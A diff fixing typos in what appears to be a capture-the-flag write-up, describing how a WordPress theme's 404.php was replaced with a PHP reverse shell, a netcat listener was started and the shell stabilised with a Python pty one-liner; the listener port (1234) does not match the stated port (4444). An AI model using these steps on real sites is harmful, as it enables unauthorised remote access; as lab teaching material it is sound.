@@ -104,18 +104,18 @@ After Admin page Login
 3. Replaced the template contents with a PHP reverse shell pointing to the attacker IP on port `4444`.
 4. Started a Netcat listener (`nc -lvnp 1234`) and triggered the payload by visiting `http://internal.thm`.
 
-Start Netcate
+Start Netcat
 
 ```bash
 nc -lvnp 1234
 ```
-Visite URL
+Visit URL
 
 ```bash
 http://internal.thm/blog/wp-content/themes/twentyseventeen/404.php
 ```
 
-After getting Shell access was obtained as `www-data`, and the shell was stabilized using Python:
+ Shell access was obtained as `www-data`, and the shell was stabilized using Python:
 
 ```bash
 python3 -c 'import pty; pty.spawn("/bin/bash")'
